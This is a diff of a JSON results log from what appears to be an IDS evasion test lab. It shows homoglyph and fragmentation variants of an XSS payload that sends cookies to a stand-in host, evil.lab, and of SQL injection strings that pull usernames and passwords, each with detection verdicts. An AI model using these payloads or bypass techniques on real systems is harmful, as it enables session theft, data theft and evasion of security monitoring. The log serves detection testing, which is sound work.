       "http_inspect: normalized Unicode homoglyphs to ASCII"
@@ -8130,7 +8731,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1795356560.9510565,
@@ -8237,7 +8838,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1795356560.690175,
@@ -8380,7 +8981,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1795356560.4682136,
@@ -8391,7 +8992,7 @@
       "category": "evasion",
       "description": "Simulates fragroute-style fragmentation / TCP stream segmenting so no single inspected unit holds the full signature."
     },
-    "evaded_payload": "<script>document.location='http://e \u2026[FRAGMENT BOUNDARY]\u2026 vil.lab/c?'+document.cookie</script>",
+    "evaded_payload": "<script>document.location='http://e …[FRAGMENT BOUNDARY]… vil.lab/c?'+document.cookie</script>",
     "normalized_payload": "<script>document.location='http://evil.lab/c?'+document.cookie</script>",
     "preprocessor_actions": [
       "stream_reassembly: defragmented packet stream & merged segments"
@@ -8468,7 +9069,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1795356560.2768545,
@@ -8554,7 +9155,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1795356560.0985851,
@@ -8623,7 +9224,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1795356559.9404957,
@@ -8673,7 +9274,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": false,
-    "verdict": "EVASION SUCCESSFUL \u2014 signature & preprocessor bypassed"
+    "verdict": "EVASION SUCCESSFUL — signature & preprocessor bypassed"
   },
   {
     "timestamp": 1795356559.8238802,
@@ -8759,7 +9360,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1795356559.7446692,
@@ -8845,7 +9446,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1795356559.6615913,
@@ -8856,7 +9457,7 @@
       "category": "sqli",
       "description": "Swaps letters for Unicode homoglyphs and mixes case to defeat case-sensitive matching."
     },
-    "evaded_payload": "<scr\u0456\u0440t>do\u03f2umEnt.locATiOn='htt\u0440://\u0435viL.l\u0430b/C?'+docum\u0435NT.co\u03bfk\u0456e</s\u03f2riPt>",
+    "evaded_payload": "<scrірt>doϲumEnt.locATiOn='httр://еviL.lаb/C?'+documеNT.coοkіe</sϲriPt>",
     "normalized_payload": "<script>documEnt.locATiOn='http://eviL.lab/C?'+documeNT.cookie</scriPt>",
     "preprocessor_actions": [
       "http_inspect: normalized Unicode homoglyphs to ASCII"
@@ -8914,7 +9515,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1795356559.5803423,
@@ -8983,7 +9584,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1795356559.552061,
@@ -9069,7 +9670,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1795356559.524266,
@@ -9080,7 +9681,7 @@
       "category": "evasion",
       "description": "Simulates fragroute-style fragmentation / TCP stream segmenting so no single inspected unit holds the full signature."
     },
-    "evaded_payload": "admin'  \u2026[FRAGMENT BOUNDARY]\u2026 OR 1=1--",
+    "evaded_payload": "admin'  …[FRAGMENT BOUNDARY]… OR 1=1--",
     "normalized_payload": "admin' OR 1=1--",
     "preprocessor_actions": [
       "stream_reassembly: defragmented packet stream & merged segments"
@@ -9157,7 +9758,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1795356559.4950178,
@@ -9205,7 +9806,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": false,
-    "verdict": "EVASION SUCCESSFUL \u2014 signature & preprocessor bypassed"
+    "verdict": "EVASION SUCCESSFUL — signature & preprocessor bypassed"
   },
   {
     "timestamp": 1795356559.4705656,
@@ -9274,7 +9875,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1795356559.4465346,
@@ -9324,7 +9925,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": false,
-    "verdict": "EVASION SUCCESSFUL \u2014 signature & preprocessor bypassed"
+    "verdict": "EVASION SUCCESSFUL — signature & preprocessor bypassed"
   },
   {
     "timestamp": 1795356559.4214664,
@@ -9393,7 +9994,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1795356559.3954196,
@@ -9443,7 +10044,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": false,
-    "verdict": "EVASION SUCCESSFUL \u2014 signature & preprocessor bypassed"
+    "verdict": "EVASION SUCCESSFUL — signature & preprocessor bypassed"
   },
   {
     "timestamp": 1795356559.3681393,
@@ -9454,7 +10055,7 @@
       "category": "sqli",
       "description": "Swaps letters for Unicode homoglyphs and mixes case to defeat case-sensitive matching."
     },
-    "evaded_payload": "\u0430dM\u0456n' Or 1=1--",
+    "evaded_payload": "аdMіn' Or 1=1--",
     "normalized_payload": "adMin' Or 1=1--",
     "preprocessor_actions": [
       "http_inspect: normalized Unicode homoglyphs to ASCII"
@@ -9531,7 +10132,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1795356559.3445702,
@@ -9600,7 +10201,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1795356559.3222458,
@@ -9669,7 +10270,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1795356559.30091,
@@ -9680,7 +10281,7 @@
       "category": "evasion",
       "description": "Simulates fragroute-style fragmentation / TCP stream segmenting so no single inspected unit holds the full signature."
     },
-    "evaded_payload": "' UNION SELECT username, \u2026[FRAGMENT BOUNDARY]\u2026  password FROM users-- -",
+    "evaded_payload": "' UNION SELECT username, …[FRAGMENT BOUNDARY]…  password FROM users-- -",
     "normalized_payload": "' UNION SELECT username, password FROM users-- -",
     "preprocessor_actions": [
       "stream_reassembly: defragmented packet stream & merged segments"
@@ -9760,7 +10361,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1795356559.2793126,
@@ -9809,7 +10410,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": false,
-    "verdict": "EVASION SUCCESSFUL \u2014 signature & preprocessor bypassed"
+    "verdict": "EVASION SUCCESSFUL — signature & preprocessor bypassed"
   },
   {
     "timestamp": 1795356559.2590559,
@@ -9880,7 +10481,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1795356559.2370772,
@@ -9931,7 +10532,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": false,
-    "verdict": "EVASION SUCCESSFUL \u2014 signature & preprocessor bypassed"
+    "verdict": "EVASION SUCCESSFUL — signature & preprocessor bypassed"
   },
   {
     "timestamp": 1795356559.214975,
@@ -10020,7 +10621,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1795356559.1941888,
@@ -10112,7 +10713,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1795356559.173006,
@@ -10123,7 +10724,7 @@
       "category": "sqli",
       "description": "Swaps letters for Unicode homoglyphs and mixes case to defeat case-sensitive matching."
     },
-    "evaded_payload": "' UnI\u03bfN SELeCT usernaMe, P\u0430sSW\u03bfrd froM uSers-- -",
+    "evaded_payload": "' UnIοN SELeCT usernaMe, PаsSWοrd froM uSers-- -",
     "normalized_payload": "' UnIoN SELeCT usernaMe, PasSWord froM uSers-- -",
     "preprocessor_actions": [
       "http_inspect: normalized Unicode homoglyphs to ASCII"
@@ -10183,7 +10784,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1795356559.154363,
@@ -10254,7 +10855,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1795356559.152393,
@@ -10325,6 +10926,6 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   }
 ]
